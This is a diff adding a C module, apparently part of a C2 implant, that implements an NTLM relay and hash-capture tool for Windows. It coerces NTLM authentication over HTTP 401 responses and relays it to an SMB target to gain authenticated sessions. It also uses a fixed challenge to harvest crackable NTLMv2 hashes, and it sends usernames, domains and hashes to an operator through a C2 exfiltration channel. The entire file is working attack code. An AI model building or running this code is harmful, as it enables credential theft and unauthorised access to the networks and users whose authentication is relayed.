@@ -1,0 +1,724 @@
+#include "mod_ntlm_relay.h"
+#include "c2_exfil.h"
+#include "c2_cmd.h"
+
+#ifdef _WIN32
+#include <winsock2.h>
+#include <ws2tcpip.h>
+#include <windows.h>
+#endif
+
+#include <stdio.h>
+#include <string.h>
+#include <stdlib.h>
+#include <stdarg.h>
+
+int mod_ntlm_relay_init(void) { return 0; }
+void mod_ntlm_relay_cleanup(void) {}
+
+#ifdef _WIN32
+
+#define RELAY_BUF_SZ 262144
+static char relay_buf[RELAY_BUF_SZ];
+static int  relay_pos = 0;
+
+static void relay_reset(void) { relay_pos = 0; relay_buf[0] = '\0'; }
+
+static void relay_append(const char *fmt, ...) {
+    va_list args;
+    va_start(args, fmt);
+    int rem = RELAY_BUF_SZ - relay_pos;
+    if (rem > 1) {
+        int w = vsnprintf(relay_buf + relay_pos, rem, fmt, args);
+        if (w > 0 && w < rem) relay_pos += w;
+    }
+    va_end(args);
+}
+
+static void relay_flush(void) {
+    if (relay_pos > 0)
+        c2_exfil("NTLM_RELAY", relay_buf, relay_pos);
+    relay_reset();
+}
+
+static void relay_hex(const unsigned char *data, size_t len, char *out, size_t out_sz) {
+    size_t j = 0;
+    for (size_t i = 0; i < len && j + 2 < out_sz; i++) {
+        out[j++] = "0123456789abcdef"[data[i] >> 4];
+        out[j++] = "0123456789abcdef"[data[i] & 0xf];
+    }
+    out[j] = '\0';
+}
+
+/* NTLM message type detection */
+#define NTLM_NEGOTIATE    1
+#define NTLM_CHALLENGE    2
+#define NTLM_AUTHENTICATE 3
+
+static int ntlm_msg_type(const unsigned char *buf, int len) {
+    if (len < 12) return 0;
+    if (memcmp(buf, "NTLMSSP\0", 8) != 0) return 0;
+    return *(int *)(buf + 8);
+}
+
+/* Relay state machine */
+typedef struct {
+    volatile int running;
+    int listen_port;
+    char target_host[256];
+    int target_port;
+    int target_proto;     /* 0=SMB, 1=LDAP, 2=HTTP */
+    SOCKET listen_sock;
+    HANDLE thread;
+    int relay_count;
+} relay_state_t;
+
+static relay_state_t g_relay = {0};
+
+#define PROTO_SMB  0
+#define PROTO_LDAP 1
+#define PROTO_HTTP 2
+
+/* ── SMB connection helpers ── */
+
+static SOCKET smb_connect(const char *host, int port) {
+    SOCKET s = socket(AF_INET, SOCK_STREAM, IPPROTO_TCP);
+    if (s == INVALID_SOCKET) return INVALID_SOCKET;
+    struct sockaddr_in sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sin_family = AF_INET;
+    sa.sin_port = htons((u_short)port);
+    sa.sin_addr.s_addr = inet_addr(host);
+    if (sa.sin_addr.s_addr == INADDR_NONE) {
+        struct hostent *he = gethostbyname(host);
+        if (!he) { closesocket(s); return INVALID_SOCKET; }
+        memcpy(&sa.sin_addr, he->h_addr, he->h_length);
+    }
+    if (connect(s, (struct sockaddr *)&sa, sizeof(sa)) != 0) {
+        closesocket(s);
+        return INVALID_SOCKET;
+    }
+    return s;
+}
+
+/* SMB2 Negotiate + SessionSetup with NTLM relay */
+
+#pragma pack(push, 1)
+typedef struct {
+    unsigned char proto[4];  /* 0xFE 'S' 'M' 'B' */
+    USHORT header_len;       /* 64 */
+    USHORT credit_charge;
+    ULONG  status;
+    USHORT command;
+    USHORT credits;
+    ULONG  flags;
+    ULONG  next_command;
+    ULONGLONG message_id;
+    ULONG  reserved;
+    ULONG  tree_id;
+    ULONGLONG session_id;
+    unsigned char signature[16];
+} smb2_header_t;
+
+typedef struct {
+    ULONG  proto_id;    /* 0x424D53FE */
+    USHORT struct_size;
+    USHORT dialect_count;
+    USHORT security_mode;
+    USHORT reserved;
+    ULONG  capabilities;
+    unsigned char client_guid[16];
+    ULONGLONG client_start_time;
+    USHORT dialects[3];  /* 0x0202, 0x0210, 0x0300 */
+} smb2_negotiate_req_t;
+#pragma pack(pop)
+
+static int smb2_negotiate(SOCKET s, unsigned char *resp, int resp_cap) {
+    unsigned char pkt[256];
+    memset(pkt, 0, sizeof(pkt));
+
+    /* NetBIOS header */
+    int body_len = 64 + 36 + 6;
+    pkt[0] = 0; pkt[1] = 0;
+    pkt[2] = (unsigned char)(body_len >> 8);
+    pkt[3] = (unsigned char)(body_len & 0xff);
+
+    smb2_header_t *hdr = (smb2_header_t *)(pkt + 4);
+    hdr->proto[0] = 0xFE; hdr->proto[1] = 'S';
+    hdr->proto[2] = 'M'; hdr->proto[3] = 'B';
+    hdr->header_len = 64;
+    hdr->credit_charge = 1;
+    hdr->command = 0;  /* NEGOTIATE */
+    hdr->credits = 1;
+    hdr->message_id = 0;
+
+    smb2_negotiate_req_t *neg = (smb2_negotiate_req_t *)(pkt + 4 + 64);
+    neg->struct_size = 36;
+    neg->dialect_count = 3;
+    neg->security_mode = 1;
+    neg->capabilities = 0;
+    neg->dialects[0] = 0x0202;
+    neg->dialects[1] = 0x0210;
+    neg->dialects[2] = 0x0300;
+
+    int total = 4 + body_len;
+    if (send(s, (char *)pkt, total, 0) != total) return -1;
+
+    int got = recv(s, (char *)resp, resp_cap, 0);
+    return got;
+}
+
+static int smb2_session_setup(SOCKET s, const unsigned char *ntlm_msg, int ntlm_len,
+                               ULONGLONG session_id, ULONGLONG msg_id,
+                               unsigned char *resp, int resp_cap) {
+    unsigned char pkt[65536];
+    memset(pkt, 0, sizeof(pkt));
+
+    int body_len = 64 + 24 + ntlm_len;
+    /* pad to 4-byte alignment */
+    int pad = (4 - (body_len % 4)) % 4;
+    body_len += pad;
+
+    pkt[0] = 0; pkt[1] = 0;
+    pkt[2] = (unsigned char)(body_len >> 8);
+    pkt[3] = (unsigned char)(body_len & 0xff);
+
+    smb2_header_t *hdr = (smb2_header_t *)(pkt + 4);
+    hdr->proto[0] = 0xFE; hdr->proto[1] = 'S';
+    hdr->proto[2] = 'M'; hdr->proto[3] = 'B';
+    hdr->header_len = 64;
+    hdr->credit_charge = 1;
+    hdr->command = 1;  /* SESSION_SETUP */
+    hdr->credits = 1;
+    hdr->message_id = msg_id;
+    hdr->session_id = session_id;
+
+    unsigned char *ss = pkt + 4 + 64;
+    *(USHORT *)ss = 25;         /* struct size */
+    ss[2] = 0;                  /* flags */
+    ss[3] = 1;                  /* security mode */
+    *(ULONG *)(ss + 4) = 0;    /* capabilities */
+    *(ULONG *)(ss + 8) = 0;    /* channel */
+    *(USHORT *)(ss + 12) = 88; /* security buffer offset (64+24) */
+    *(USHORT *)(ss + 14) = (USHORT)ntlm_len;
+    *(ULONGLONG *)(ss + 16) = 0; /* previous session id */
+    memcpy(ss + 24, ntlm_msg, ntlm_len);
+
+    int total = 4 + body_len;
+    if (send(s, (char *)pkt, total, 0) != total) return -1;
+
+    int got = recv(s, (char *)resp, resp_cap, 0);
+    return got;
+}
+
+static int extract_ntlm_from_smb2(const unsigned char *resp, int resp_len,
+                                   unsigned char *ntlm_out, int ntlm_cap,
+                                   ULONGLONG *session_id) {
+    if (resp_len < 4 + 64 + 8) return 0;
+    const smb2_header_t *hdr = (const smb2_header_t *)(resp + 4);
+    *session_id = hdr->session_id;
+
+    const unsigned char *ss = resp + 4 + 64;
+    USHORT sec_offset = *(USHORT *)(ss + 4);
+    USHORT sec_len = *(USHORT *)(ss + 6);
+    if (sec_len < 12 || sec_offset + sec_len > (USHORT)resp_len) return 0;
+    if (sec_len > ntlm_cap) return 0;
+
+    const unsigned char *sec_buf = resp + sec_offset;
+    memcpy(ntlm_out, sec_buf, sec_len);
+    return sec_len;
+}
+
+/* ── HTTP NTLM capture listener ── */
+
+static int send_http_401(SOCKET client) {
+    const char *resp =
+        "HTTP/1.1 401 Unauthorized\r\n"
+        "WWW-Authenticate: NTLM\r\n"
+        "Content-Length: 0\r\n"
+        "Connection: keep-alive\r\n\r\n";
+    return send(client, resp, (int)strlen(resp), 0);
+}
+
+static int send_http_401_challenge(SOCKET client, const unsigned char *challenge, int chal_len) {
+    char b64[8192];
+    DWORD b64_len = sizeof(b64);
+    CryptBinaryToStringA(challenge, chal_len,
+                         CRYPT_STRING_BASE64 | CRYPT_STRING_NOCRLF,
+                         b64, &b64_len);
+
+    char resp[16384];
+    int rlen = snprintf(resp, sizeof(resp),
+        "HTTP/1.1 401 Unauthorized\r\n"
+        "WWW-Authenticate: NTLM %s\r\n"
+        "Content-Length: 0\r\n"
+        "Connection: keep-alive\r\n\r\n", b64);
+    return send(client, resp, rlen, 0);
+}
+
+static int send_http_200(SOCKET client) {
+    const char *resp =
+        "HTTP/1.1 200 OK\r\n"
+        "Content-Length: 2\r\n"
+        "Connection: close\r\n\r\n"
+        "OK";
+    return send(client, resp, (int)strlen(resp), 0);
+}
+
+static int extract_ntlm_from_http(const char *req, int req_len,
+                                   unsigned char *ntlm_out, int ntlm_cap) {
+    const char *auth = strstr(req, "Authorization: NTLM ");
+    if (!auth) auth = strstr(req, "authorization: NTLM ");
+    if (!auth) return 0;
+    auth += 20;
+    const char *end = strstr(auth, "\r\n");
+    if (!end) return 0;
+    int b64_len = (int)(end - auth);
+    DWORD out_len = ntlm_cap;
+    if (!CryptStringToBinaryA(auth, b64_len, CRYPT_STRING_BASE64,
+                               ntlm_out, &out_len, NULL, NULL))
+        return 0;
+    return (int)out_len;
+}
+
+/* ── Relay: HTTP capture → SMB target ── */
+
+static void handle_relay_client(SOCKET client) {
+    char req[65536];
+    unsigned char ntlm_buf[65536];
+    unsigned char smb_resp[65536];
+    SOCKET target_sock = INVALID_SOCKET;
+    ULONGLONG smb_session_id = 0;
+
+    /* Phase 1: trigger NTLM with 401 */
+    send_http_401(client);
+
+    /* Phase 2: receive Type 1 (Negotiate) */
+    int rlen = recv(client, req, sizeof(req) - 1, 0);
+    if (rlen <= 0) goto done;
+    req[rlen] = '\0';
+
+    int ntlm_len = extract_ntlm_from_http(req, rlen, ntlm_buf, sizeof(ntlm_buf));
+    if (ntlm_len < 12 || ntlm_msg_type(ntlm_buf, ntlm_len) != NTLM_NEGOTIATE) {
+        relay_append("{\"error\":\"No NTLM Negotiate received\"}\n");
+        relay_flush();
+        goto done;
+    }
+
+    relay_append("{\"phase\":\"negotiate\",\"type1_len\":%d}\n", ntlm_len);
+
+    /* Connect to target SMB and negotiate */
+    target_sock = smb_connect(g_relay.target_host, g_relay.target_port);
+    if (target_sock == INVALID_SOCKET) {
+        relay_append("{\"error\":\"Cannot connect to target %s:%d\"}\n",
+                     g_relay.target_host, g_relay.target_port);
+        relay_flush();
+        send_http_200(client);
+        goto done;
+    }
+
+    int neg_len = smb2_negotiate(target_sock, smb_resp, sizeof(smb_resp));
+    if (neg_len <= 0) {
+        relay_append("{\"error\":\"SMB negotiate failed\"}\n");
+        relay_flush();
+        goto done;
+    }
+
+    /* Send Type 1 to target in SessionSetup */
+    memset(smb_resp, 0, sizeof(smb_resp));
+    int ss_len = smb2_session_setup(target_sock, ntlm_buf, ntlm_len,
+                                     0, 1, smb_resp, sizeof(smb_resp));
+    if (ss_len <= 0) {
+        relay_append("{\"error\":\"SessionSetup Type1 failed\"}\n");
+        relay_flush();
+        goto done;
+    }
+
+    /* Extract Type 2 (Challenge) from SMB response */
+    unsigned char type2[65536];
+    int type2_len = extract_ntlm_from_smb2(smb_resp, ss_len, type2, sizeof(type2),
+                                            &smb_session_id);
+    if (type2_len < 12 || ntlm_msg_type(type2, type2_len) != NTLM_CHALLENGE) {
+        relay_append("{\"error\":\"No NTLM Challenge from target\"}\n");
+        relay_flush();
+        goto done;
+    }
+
+    relay_append("{\"phase\":\"challenge\",\"type2_len\":%d,\"session\":\"0x%llx\"}\n",
+                 type2_len, (unsigned long long)smb_session_id);
+
+    /* Send Type 2 challenge back to HTTP client */
+    send_http_401_challenge(client, type2, type2_len);
+
+    /* Phase 3: receive Type 3 (Authenticate) from HTTP client */
+    rlen = recv(client, req, sizeof(req) - 1, 0);
+    if (rlen <= 0) goto done;
+    req[rlen] = '\0';
+
+    ntlm_len = extract_ntlm_from_http(req, rlen, ntlm_buf, sizeof(ntlm_buf));
+    if (ntlm_len < 12 || ntlm_msg_type(ntlm_buf, ntlm_len) != NTLM_AUTHENTICATE) {
+        relay_append("{\"error\":\"No NTLM Authenticate received\"}\n");
+        relay_flush();
+        goto done;
+    }
+
+    /* Extract username/domain from Type 3 for logging */
+    if (ntlm_len > 72) {
+        USHORT dom_len = *(USHORT *)(ntlm_buf + 28);
+        ULONG  dom_off = *(ULONG *)(ntlm_buf + 32);
+        USHORT usr_len = *(USHORT *)(ntlm_buf + 36);
+        ULONG  usr_off = *(ULONG *)(ntlm_buf + 40);
+
+        char domain[256] = {0}, user[256] = {0};
+        if (dom_off + dom_len <= (ULONG)ntlm_len && dom_len < 512) {
+            WideCharToMultiByte(CP_UTF8, 0, (LPCWCH)(ntlm_buf + dom_off),
+                                dom_len / 2, domain, sizeof(domain) - 1, NULL, NULL);
+        }
+        if (usr_off + usr_len <= (ULONG)ntlm_len && usr_len < 512) {
+            WideCharToMultiByte(CP_UTF8, 0, (LPCWCH)(ntlm_buf + usr_off),
+                                usr_len / 2, user, sizeof(user) - 1, NULL, NULL);
+        }
+        relay_append("{\"phase\":\"authenticate\",\"domain\":\"%s\","
+                     "\"user\":\"%s\",\"type3_len\":%d}\n",
+                     domain, user, ntlm_len);
+    }
+
+    /* Forward Type 3 to target SMB */
+    memset(smb_resp, 0, sizeof(smb_resp));
+    ss_len = smb2_session_setup(target_sock, ntlm_buf, ntlm_len,
+                                 smb_session_id, 2, smb_resp, sizeof(smb_resp));
+    if (ss_len <= 0) {
+        relay_append("{\"error\":\"SessionSetup Type3 failed\"}\n");
+        relay_flush();
+        goto done;
+    }
+
+    /* Check result */
+    if (ss_len >= 4 + 16) {
+        const smb2_header_t *rhdr = (const smb2_header_t *)(smb_resp + 4);
+        if (rhdr->status == 0) {
+            relay_append("{\"phase\":\"complete\",\"status\":\"success\","
+                         "\"target\":\"%s:%d\",\"session\":\"0x%llx\"}\n",
+                         g_relay.target_host, g_relay.target_port,
+                         (unsigned long long)smb_session_id);
+            g_relay.relay_count++;
+        } else {
+            relay_append("{\"phase\":\"complete\",\"status\":\"rejected\","
+                         "\"ntstatus\":\"0x%08lx\"}\n", rhdr->status);
+        }
+    }
+
+    relay_flush();
+    send_http_200(client);
+
+done:
+    if (target_sock != INVALID_SOCKET) closesocket(target_sock);
+    closesocket(client);
+}
+
+static DWORD WINAPI relay_listener_thread(LPVOID param) {
+    (void)param;
+    WSADATA wsa;
+    WSAStartup(MAKEWORD(2, 2), &wsa);
+
+    g_relay.listen_sock = socket(AF_INET, SOCK_STREAM, IPPROTO_TCP);
+    if (g_relay.listen_sock == INVALID_SOCKET) {
+        relay_append("{\"error\":\"Cannot create socket\"}\n");
+        relay_flush();
+        g_relay.running = 0;
+        return 1;
+    }
+
+    int reuse = 1;
+    setsockopt(g_relay.listen_sock, SOL_SOCKET, SO_REUSEADDR,
+               (char *)&reuse, sizeof(reuse));
+
+    struct sockaddr_in sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sin_family = AF_INET;
+    sa.sin_addr.s_addr = INADDR_ANY;
+    sa.sin_port = htons((u_short)g_relay.listen_port);
+
+    if (bind(g_relay.listen_sock, (struct sockaddr *)&sa, sizeof(sa)) != 0) {
+        relay_append("{\"error\":\"Bind failed on port %d\"}\n", g_relay.listen_port);
+        relay_flush();
+        closesocket(g_relay.listen_sock);
+        g_relay.running = 0;
+        return 1;
+    }
+
+    listen(g_relay.listen_sock, 5);
+    relay_append("{\"type\":\"relay_started\",\"listen_port\":%d,"
+                 "\"target\":\"%s:%d\"}\n",
+                 g_relay.listen_port, g_relay.target_host, g_relay.target_port);
+    relay_flush();
+
+    while (g_relay.running) {
+        fd_set fds;
+        struct timeval tv = { 2, 0 };
+        FD_ZERO(&fds);
+        FD_SET(g_relay.listen_sock, &fds);
+        int r = select(0, &fds, NULL, NULL, &tv);
+        if (r <= 0) continue;
+
+        SOCKET client = accept(g_relay.listen_sock, NULL, NULL);
+        if (client == INVALID_SOCKET) continue;
+
+        handle_relay_client(client);
+    }
+
+    closesocket(g_relay.listen_sock);
+    g_relay.listen_sock = INVALID_SOCKET;
+    return 0;
+}
+
+static void do_relay_start(const char *args) {
+    if (g_relay.running) {
+        relay_append("{\"error\":\"Relay already running on port %d\"}\n",
+                     g_relay.listen_port);
+        relay_flush();
+        return;
+    }
+
+    /* parse: target_host:target_port[:listen_port] */
+    char host[256] = {0};
+    int tport = 445, lport = 8080;
+
+    const char *colon1 = strchr(args, ':');
+    if (!colon1) {
+        strncpy(host, args, sizeof(host) - 1);
+    } else {
+        int hlen = (int)(colon1 - args);
+        if (hlen >= (int)sizeof(host)) hlen = sizeof(host) - 1;
+        memcpy(host, args, hlen);
+        host[hlen] = '\0';
+        tport = atoi(colon1 + 1);
+        const char *colon2 = strchr(colon1 + 1, ':');
+        if (colon2) lport = atoi(colon2 + 1);
+    }
+
+    if (!host[0] || tport <= 0) {
+        relay_append("{\"error\":\"Usage: relay <target>:<port>[:<listen_port>]\"}\n");
+        relay_flush();
+        return;
+    }
+
+    strncpy(g_relay.target_host, host, sizeof(g_relay.target_host) - 1);
+    g_relay.target_port = tport;
+    g_relay.listen_port = lport;
+    g_relay.target_proto = PROTO_SMB;
+    g_relay.running = 1;
+    g_relay.relay_count = 0;
+
+    g_relay.thread = CreateThread(NULL, 0, relay_listener_thread, NULL, 0, NULL);
+    if (!g_relay.thread) {
+        g_relay.running = 0;
+        relay_append("{\"error\":\"Cannot create relay thread\"}\n");
+        relay_flush();
+    }
+}
+
+static void do_relay_stop(void) {
+    if (!g_relay.running) {
+        relay_append("{\"status\":\"not_running\"}\n");
+        relay_flush();
+        return;
+    }
+
+    g_relay.running = 0;
+    if (g_relay.listen_sock != INVALID_SOCKET) {
+        closesocket(g_relay.listen_sock);
+        g_relay.listen_sock = INVALID_SOCKET;
+    }
+    if (g_relay.thread) {
+        WaitForSingleObject(g_relay.thread, 5000);
+        CloseHandle(g_relay.thread);
+        g_relay.thread = NULL;
+    }
+
+    relay_append("{\"type\":\"relay_stopped\",\"total_relays\":%d}\n",
+                 g_relay.relay_count);
+    relay_flush();
+}
+
+static void do_relay_status(void) {
+    relay_append("{\"type\":\"relay_status\",\"running\":%s,"
+                 "\"listen_port\":%d,\"target\":\"%s:%d\","
+                 "\"relay_count\":%d}\n",
+                 g_relay.running ? "true" : "false",
+                 g_relay.listen_port,
+                 g_relay.target_host, g_relay.target_port,
+                 g_relay.relay_count);
+    relay_flush();
+}
+
+/* ── One-shot NTLM hash capture (no relay, just grab NTLMv2) ── */
+
+static void do_capture(const char *args) {
+    int port = args && args[0] ? atoi(args) : 8080;
+    if (port <= 0) port = 8080;
+
+    WSADATA wsa;
+    WSAStartup(MAKEWORD(2, 2), &wsa);
+
+    SOCKET lsock = socket(AF_INET, SOCK_STREAM, IPPROTO_TCP);
+    if (lsock == INVALID_SOCKET) {
+        relay_append("{\"error\":\"Cannot create socket\"}\n");
+        relay_flush();
+        return;
+    }
+
+    int reuse = 1;
+    setsockopt(lsock, SOL_SOCKET, SO_REUSEADDR, (char *)&reuse, sizeof(reuse));
+
+    struct sockaddr_in sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sin_family = AF_INET;
+    sa.sin_addr.s_addr = INADDR_ANY;
+    sa.sin_port = htons((u_short)port);
+
+    if (bind(lsock, (struct sockaddr *)&sa, sizeof(sa)) != 0 ||
+        listen(lsock, 5) != 0) {
+        relay_append("{\"error\":\"Bind/listen failed on port %d\"}\n", port);
+        relay_flush();
+        closesocket(lsock);
+        return;
+    }
+
+    relay_append("{\"type\":\"capture_started\",\"port\":%d}\n", port);
+    relay_flush();
+
+    /* static challenge for hash cracking */
+    unsigned char challenge_blob[] = {
+        'N','T','L','M','S','S','P',0,
+        2,0,0,0, 0,0, 0,0,
+        56,0,0,0,
+        0x33,0x82,0x8a,0xe2,
+        0x01,0x23,0x45,0x67, 0x89,0xab,0xcd,0xef,
+        0,0,0,0,0,0,0,0,
+        0,0, 0,0, 0,0,0,0,
+        0x06,0x01,0x00,0x00, 0x00,0x00,0x00,0x0f
+    };
+
+    /* wait for single connection with 30s timeout */
+    fd_set fds;
+    struct timeval tv = { 30, 0 };
+    FD_ZERO(&fds);
+    FD_SET(lsock, &fds);
+    if (select(0, &fds, NULL, NULL, &tv) <= 0) {
+        relay_append("{\"error\":\"Capture timeout\"}\n");
+        relay_flush();
+        closesocket(lsock);
+        return;
+    }
+
+    SOCKET client = accept(lsock, NULL, NULL);
+    closesocket(lsock);
+    if (client == INVALID_SOCKET) return;
+
+    char req[65536];
+    unsigned char ntlm_buf[65536];
+
+    send_http_401(client);
+
+    int rlen = recv(client, req, sizeof(req) - 1, 0);
+    if (rlen <= 0) { closesocket(client); return; }
+    req[rlen] = '\0';
+
+    int ntlm_len = extract_ntlm_from_http(req, rlen, ntlm_buf, sizeof(ntlm_buf));
+    if (ntlm_len < 12 || ntlm_msg_type(ntlm_buf, ntlm_len) != NTLM_NEGOTIATE) {
+        closesocket(client);
+        return;
+    }
+
+    send_http_401_challenge(client, challenge_blob, sizeof(challenge_blob));
+
+    rlen = recv(client, req, sizeof(req) - 1, 0);
+    if (rlen <= 0) { closesocket(client); return; }
+    req[rlen] = '\0';
+
+    ntlm_len = extract_ntlm_from_http(req, rlen, ntlm_buf, sizeof(ntlm_buf));
+    if (ntlm_len > 72 && ntlm_msg_type(ntlm_buf, ntlm_len) == NTLM_AUTHENTICATE) {
+        USHORT dom_len  = *(USHORT *)(ntlm_buf + 28);
+        ULONG  dom_off  = *(ULONG *)(ntlm_buf + 32);
+        USHORT usr_len  = *(USHORT *)(ntlm_buf + 36);
+        ULONG  usr_off  = *(ULONG *)(ntlm_buf + 40);
+        USHORT ntlm_r_len = *(USHORT *)(ntlm_buf + 20);
+        ULONG  ntlm_r_off = *(ULONG *)(ntlm_buf + 24);
+
+        char domain[256] = {0}, user[256] = {0};
+        if (dom_off + dom_len <= (ULONG)ntlm_len)
+            WideCharToMultiByte(CP_UTF8, 0, (LPCWCH)(ntlm_buf + dom_off),
+                                dom_len / 2, domain, sizeof(domain) - 1, NULL, NULL);
+        if (usr_off + usr_len <= (ULONG)ntlm_len)
+            WideCharToMultiByte(CP_UTF8, 0, (LPCWCH)(ntlm_buf + usr_off),
+                                usr_len / 2, user, sizeof(user) - 1, NULL, NULL);
+
+        if (ntlm_r_off + ntlm_r_len <= (ULONG)ntlm_len && ntlm_r_len >= 24) {
+            char ntlm_hex[131072];
+            relay_hex(ntlm_buf + ntlm_r_off, ntlm_r_len, ntlm_hex, sizeof(ntlm_hex));
+
+            char hash_line[131072];
+            snprintf(hash_line, sizeof(hash_line),
+                     "%s::%s:0123456789abcdef:%.48s:%s",
+                     user, domain, ntlm_hex, ntlm_hex + 48);
+
+            relay_append("{\"type\":\"ntlmv2_hash\",\"user\":\"%s\","
+                         "\"domain\":\"%s\",\"hash\":\"%s\"}\n",
+                         user, domain, hash_line);
+        }
+    }
+
+    send_http_200(client);
+    closesocket(client);
+    relay_flush();
+}
+
+#endif /* _WIN32 */
+
+/* ── built-in tool entry point ── */
+
+void bt_ntlmrelay(const char *subcmd) {
+#ifdef _WIN32
+    if (!subcmd || !subcmd[0]) return;
+    if (strncmp(subcmd, "start ", 6) == 0) {
+        do_relay_start(subcmd + 6);
+    } else if (strcmp(subcmd, "stop") == 0) {
+        do_relay_stop();
+    } else if (strcmp(subcmd, "status") == 0) {
+        do_relay_status();
+    } else if (strncmp(subcmd, "capture", 7) == 0) {
+        const char *arg = subcmd[7] == ' ' ? subcmd + 8 : "";
+        do_capture(arg);
+    }
+#endif
+}
+
+/* ── trigger (C2 command dispatch) ── */
+
+int mod_ntlm_relay_trigger(const char *host, int port) {
+    (void)host; (void)port;
+#ifdef _WIN32
+    const char *arg = c2_cmd_get_arg();
+    if (!arg || !arg[0]) return 0;
+
+    if (strncmp(arg, "relay:", 6) == 0) {
+        if (strcmp(arg + 6, "stop") == 0) {
+            do_relay_stop();
+        } else if (strcmp(arg + 6, "status") == 0) {
+            do_relay_status();
+        } else {
+            do_relay_start(arg + 6);
+        }
+    } else if (strncmp(arg, "capture", 7) == 0) {
+        const char *a = arg[7] == ':' ? arg + 8 : "";
+        do_capture(a);
+    }
+#endif
+    return 0;
+}
+
+int mod_ntlm_relay_tick(const char *host, int port) {
+    (void)host; (void)port;
+    return 0;
+}
